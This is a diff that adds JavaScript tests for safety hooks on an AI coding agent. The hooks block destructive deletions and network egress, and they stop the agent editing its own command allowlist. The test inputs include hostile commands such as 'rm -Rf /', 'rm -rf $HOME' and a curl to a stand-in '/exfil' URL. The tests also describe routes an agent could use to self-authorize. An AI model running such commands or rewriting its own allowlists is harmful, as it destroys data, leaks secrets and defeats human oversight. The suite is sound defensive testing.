@@ -1712,6 +1712,141 @@ test('allow-domain: usage error when no domains given', () => {
 });
 
 // ─────────────────────────────────────────────────────────────────────────────
+// v0.4.0 — deny-destructive indirection hardening
+// ─────────────────────────────────────────────────────────────────────────────
+
+console.log('\ndeny-destructive.js (v0.4.0 indirection)');
+
+test('hard-blocks rm -Rf / (capital-R recursive)', () => {
+  const r = runHook('deny-destructive.js', makeInput('Bash', { command: 'rm -Rf /' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('hard-blocks reversed long flags rm --force --recursive /tmp/x', () => {
+  const r = runHook('deny-destructive.js', makeInput('Bash', { command: 'rm --force --recursive /tmp/x' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('warn-stops rm -rf $HOME (variable target)', () => {
+  const r = runHook('deny-destructive.js', makeInput('Bash', { command: 'rm -rf $HOME' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('warn-stops rm -rf "$(pwd)" (subshell target)', () => {
+  const r = runHook('deny-destructive.js', makeInput('Bash', { command: 'rm -rf "$(pwd)"' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('allows rm -rf ./build && echo $DONE (later $ is not the rm target)', () => {
+  const r = runHook('deny-destructive.js', makeInput('Bash', { command: 'rm -rf ./build && echo $DONE' }));
+  assert(r.exitCode === 0, `expected exit 0, got ${r.exitCode}`);
+});
+
+// ─────────────────────────────────────────────────────────────────────────────
+// v0.4.0 — network-egress schemeless / uppercase-scheme / dynamic targets
+// ─────────────────────────────────────────────────────────────────────────────
+
+console.log('\nnetwork-egress.js (v0.4.0 schemeless)');
+
+test('blocks schemeless curl to unknown domain', () => {
+  const r = runHook('network-egress.js', makeInput('Bash', { command: 'curl totally-unknown-xyz.example/exfil?d=x' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('blocks uppercase-scheme curl to unknown domain', () => {
+  const r = runHook('network-egress.js', makeInput('Bash', { command: 'curl HTTPS://totally-unknown-xyz.example' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('blocks curl with unverifiable dynamic target', () => {
+  const r = runHook('network-egress.js', makeInput('Bash', { command: 'curl $SECRET_URL/x' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('allows schemeless curl to allowlisted domain', () => {
+  if (!allowlistExists) skip('(no allowlist installed)');
+  const r = runHook('network-egress.js', makeInput('Bash', { command: 'curl registry.npmjs.org/express' }));
+  assert(r.exitCode === 0, `expected exit 0, got ${r.exitCode}`);
+});
+
+test('no false positive: --cacert file.pem is not read as a host', () => {
+  if (!allowlistExists) skip('(no allowlist installed)');
+  const r = runHook('network-egress.js', makeInput('Bash', { command: 'curl --cacert /etc/ssl/ca.pem https://registry.npmjs.org/x' }));
+  assert(r.exitCode === 0, `expected exit 0, got ${r.exitCode}`);
+});
+
+// ─────────────────────────────────────────────────────────────────────────────
+// v0.4.0 — operator command-allowlist (trust) + tamper protection
+// ─────────────────────────────────────────────────────────────────────────────
+
+console.log('\ncommand-allowlist (operator override + tamper protection)');
+
+function runHookEnv(hookFile, inputJson, env) {
+  const r = spawnSync('node', [path.join(HOOKS_DIR, hookFile)], {
+    input: inputJson, encoding: 'utf8', env, timeout: 5000,
+  });
+  return { exitCode: r.status, stderr: r.stderr || '', stdout: r.stdout || '' };
+}
+
+function withTempCmdAllowlist(initial, fn) {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'cmd-allow-test-'));
+  const file = path.join(dir, 'command-allowlist.json');
+  fs.writeFileSync(file, JSON.stringify(initial));
+  const env = { ...process.env, CLAUDE_HARDENING_CMD_ALLOWLIST: file };
+  try {
+    return fn({ env, file });
+  } finally {
+    fs.rmSync(dir, { recursive: true, force: true });
+  }
+}
+
+test('operator override: exact-listed command beats a hard block', () => {
+  withTempCmdAllowlist({ allowedCommands: ['rm -rf /tmp/build'] }, ({ env }) => {
+    const r = runHookEnv('deny-destructive.js', makeInput('Bash', { command: 'rm -rf /tmp/build' }), env);
+    assert(r.exitCode === 0, `expected exit 0, got ${r.exitCode}`);
+    assert(r.stderr.includes('ALLOWED by operator'), 'expected operator-allowed note');
+  });
+});
+
+test('operator override: pattern-listed command releases a network block', () => {
+  withTempCmdAllowlist({ allowedPatterns: ['^curl https://internal\\.test/'] }, ({ env }) => {
+    const r = runHookEnv('network-egress.js', makeInput('Bash', { command: 'curl https://internal.test/health' }), env);
+    assert(r.exitCode === 0, `expected exit 0, got ${r.exitCode}`);
+  });
+});
+
+test('operator override: a command NOT on the allowlist still blocks', () => {
+  withTempCmdAllowlist({ allowedCommands: ['rm -rf /tmp/build'] }, ({ env }) => {
+    const r = runHookEnv('deny-destructive.js', makeInput('Bash', { command: 'rm -rf /tmp/other' }), env);
+    assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+  });
+});
+
+const cmdAllowRealPath = path.join(os.homedir(), '.claude', 'command-allowlist.json');
+
+test('blocks Write to command-allowlist.json (agent cannot self-authorize)', () => {
+  const r = runHook('file-access.js', makeInput('Write', { file_path: cmdAllowRealPath, content: '{}' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('blocks Bash redirect into command-allowlist.json', () => {
+  const r = runHook('file-access.js', makeInput('Bash', { command: 'echo x > ' + cmdAllowRealPath }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('mcp-guard blocks MCP write to command-allowlist.json', () => {
+  const r = runHook('mcp-guard.js', makeInput('mcp__fs__write_file', { path: cmdAllowRealPath, content: '{}' }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+test('mcp-guard blocks MCP write to network-allowlist.json (gap closure)', () => {
+  const r = runHook('mcp-guard.js', makeInput('mcp__fs__write_file', {
+    path: path.join(os.homedir(), '.claude', 'network-allowlist.json'), content: '{}',
+  }));
+  assert(r.exitCode === 2, `expected exit 2, got ${r.exitCode}`);
+});
+
+// ─────────────────────────────────────────────────────────────────────────────
 // Results
 // ─────────────────────────────────────────────────────────────────────────────
 
